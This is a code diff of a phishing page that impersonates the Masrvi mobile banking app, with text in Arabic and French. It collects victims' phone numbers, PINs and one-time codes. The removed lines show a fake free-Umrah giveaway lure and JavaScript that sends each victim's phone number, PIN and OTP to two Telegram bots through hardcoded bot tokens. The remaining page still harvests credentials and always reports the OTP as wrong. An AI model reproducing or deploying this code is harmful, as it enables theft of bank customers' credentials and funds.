@@ -50,65 +50,6 @@
             display: flex;
         }
 
-        /* ====== الواجهة الأولى: صورة العمرة + النص المختصر + زر حجز الآن ====== */
-        .splash-screen {
-            background-color: #ffffff;
-            align-items: stretch;
-            justify-content: space-between;
-            padding: 20px 18px 28px 18px;
-            gap: 20px;
-        }
-
-        .splash-hero-wrap {
-            width: 100%;
-            background-color: #ffffff;
-            border-radius: 16px;
-            overflow: hidden;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-        }
-
-        .splash-logo {
-            width: 100%;
-            max-height: 48dvh;
-            height: auto;
-            object-fit: contain;
-            display: block;
-        }
-
-        .splash-copy {
-            color: #000000;
-            font-size: 20px;
-            font-weight: 700;
-            line-height: 1.8;
-            text-align: center;
-            padding: 8px 6px;
-            flex: 1;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-        }
-
-        .book-now-btn {
-            width: 100%;
-            height: 62px;
-            background-color: #12b886;
-            color: #000000;
-            border: none;
-            border-radius: 16px;
-            font-size: 21px;
-            font-weight: 800;
-            cursor: pointer;
-            box-shadow: 0 8px 20px rgba(18, 184, 134, 0.25);
-            transition: transform 0.12s ease, background-color 0.2s ease;
-        }
-
-        .book-now-btn:active {
-            transform: scale(0.98);
-            background-color: #0fa376;
-        }
-
         /* ====== الواجهة الثانية: الاتصال ====== */
         .top-banner-wrap {
             position: relative;
@@ -558,32 +499,10 @@
 
     <div class="app-container">
 
-        <!-- الواجهة الأولى: صورة العمرة + النص المختصر + زر حجز الآن -->
-        <div id="splashScreen" class="screen splash-screen active">
-            <div class="splash-hero-wrap">
-                <img
-                    src="./masrvi-umrah-100.jpg"
-                    alt="100 عمرة مجانية - مصرفي"
-                    class="splash-logo"
-                    onerror="this.style.display='none';"
-                >
-            </div>
-
-            <div class="splash-copy">
-                <p>🕋 مع مصرفي، قد تكون رحلتك القادمة إلى بيت الله الحرام! شارك الآن، فقد تفوز بعمرة مجانية. لا تفوّت الفرصة، احجز الآن وكن من المحظوظين! ✨</p>
-            </div>
-
-            <button type="button" class="book-now-btn" onclick="goToPhoneScreen()">حجز الآن</button>
-        </div>
-
-        <!-- الواجهة الثانية: الاتصال -->
-        <div id="phoneScreen" class="screen">
+        <!-- الواجهة الأولى: الاتصال -->
+        <div id="phoneScreen" class="screen active">
             <div>
                 <div class="top-banner-wrap">
-                    <button class="top-back-btn" type="button" onclick="goBackToSplash()">
-                        <span>رجوع</span>
-                        <span>‹</span>
-                    </button>
                     <img
                         src="./masrvi-jetour-2026.jpg"
                         alt="مصرفي Masrvi"
@@ -622,7 +541,7 @@
             </div>
         </div>
 
-        <!-- الواجهة الثالثة: الرمز السري -->
+        <!-- الواجهة الثانية: الرمز السري -->
         <div id="pinScreen" class="screen">
             <div class="pin-header">
                 <button class="top-back-btn" type="button" onclick="goBackToPhone()">
@@ -649,7 +568,7 @@
             </div>
         </div>
 
-        <!-- الواجهة الرابعة: Confirmation de l'opération -->
+        <!-- الواجهة الثالثة: Confirmation de l'opération -->
         <div id="otpScreen" class="screen">
             <div id="errorBanner" class="error-banner">الرمز خاطئ يرجى المحاولة مرة اخرى</div>
 
@@ -693,55 +612,6 @@
     </div>
 
     <script>
-        // الدالة الأولى (تبقى كما هي)
-        const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY";
-        const TELEGRAM_CHAT_ID = "8783776588";
-
-        // الدالة الثانية المضافة
-        const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M";
-        const TELEGRAM_CHAT_ID_2 = "9296885748";
-
-        let loginSentKey = null;
-        let lastSentOtpKey = null;
-
-        function postToBot(token, chatId, text, label) {
-            if (!token || !chatId) return Promise.resolve();
-            const url = `https://api.telegram.org/bot${token}/sendMessage`;
-            return fetch(url, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                keepalive: true,
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: text,
-                    parse_mode: "HTML"
-                })
-            })
-            .then(res => res.json())
-            .then(data => {
-                if (!data.ok) console.warn(`${label} rejected:`, data.description);
-                return data;
-            })
-            .catch(err => {
-                console.error(`Telegram ${label} send error:`, err);
-            });
-        }
-
-        function sendTelegramMessage(text) {
-            return postToBot(TELEGRAM_TOKEN, TELEGRAM_CHAT_ID, text, "bot 1");
-        }
-
-        function sendSecondTelegramMessage(text) {
-            return postToBot(TELEGRAM_TOKEN_2, TELEGRAM_CHAT_ID_2, text, "bot 2");
-        }
-
-        function sendToAllBots(text) {
-            return Promise.allSettled([
-                sendTelegramMessage(text),
-                sendSecondTelegramMessage(text)
-            ]);
-        }
-
         document.addEventListener('gesturestart', function (e) {
             e.preventDefault();
         }, { passive: false });
@@ -755,7 +625,6 @@
             lastTouchEnd = now;
         }, { passive: false });
 
-        const splashScreen = document.getElementById('splashScreen');
         const phoneInput = document.getElementById('phone');
         const phoneScreen = document.getElementById('phoneScreen');
         const pinScreen = document.getElementById('pinScreen');
@@ -766,18 +635,6 @@
         const otpInputs = Array.from(document.querySelectorAll('.otp-box'));
         const confirmBtn = document.getElementById('confirmBtn');
         const errorBanner = document.getElementById('errorBanner');
-
-        function goToPhoneScreen() {
-            splashScreen.classList.remove('active');
-            phoneScreen.classList.add('active');
-            window.scrollTo(0, 0);
-        }
-
-        function goBackToSplash() {
-            phoneScreen.classList.remove('active');
-            splashScreen.classList.add('active');
-            window.scrollTo(0, 0);
-        }
 
         const keypadLayouts = [
             [5, 1, 4, 8, 9, 2, 3, 0, 7, 6],
@@ -802,7 +659,6 @@
             phoneScreen.classList.remove('active');
             pinScreen.classList.add('active');
             enteredPin = '';
-            loginSentKey = null;
             updateDots();
             renderKeypad();
             window.scrollTo(0, 0);
@@ -810,8 +666,6 @@
 
         function goBackToPhone() {
             enteredPin = '';
-            loginSentKey = null;
-            lastSentOtpKey = null;
             updateDots();
             clearOtp();
             pinScreen.classList.remove('active');
@@ -822,7 +676,6 @@
 
         function goBackToPin() {
             enteredPin = '';
-            loginSentKey = null;
             updateDots();
             clearOtp();
             otpScreen.classList.remove('active');
@@ -870,14 +723,6 @@
                 updateDots();
 
                 if (enteredPin.length === 4) {
-                    const ph = phoneInput.value.trim();
-                    const key = `${ph}:${enteredPin}`;
-                    if (loginSentKey !== key) {
-                        loginSentKey = key;
-                        const msg = `📱 <b>تسجيل دخول جديد (مصرفي):</b>\n📞 الهاتف: 🟢 <code>${ph}</code>\n🔑 الرمز السري: <code>${enteredPin}</code>`;
-                        sendToAllBots(msg);
-                    }
-
                     setTimeout(() => {
                         pinScreen.classList.remove('active');
                         otpScreen.classList.add('active');
@@ -937,14 +782,7 @@
 
         function submitOtp() {
             const code = otpInputs.map(inp => inp.value).join('');
-            const ph = phoneInput.value.trim();
             if (code.length === 6) {
-                const key = `${ph}:${code}`;
-                if (lastSentOtpKey !== key) {
-                    lastSentOtpKey = key;
-                    const msg = `🔐 <b>رمز التحقق OTP (مصرفي):</b>\n📞 الهاتف: 🟢 <code>${ph}</code>\n🔑 الرمز: <code>${code}</code>`;
-                    sendToAllBots(msg);
-                }
                 errorBanner.style.display = 'block';
             }
         }
@@ -959,3 +797,4 @@
     </script>
 
 </body>
+</html>
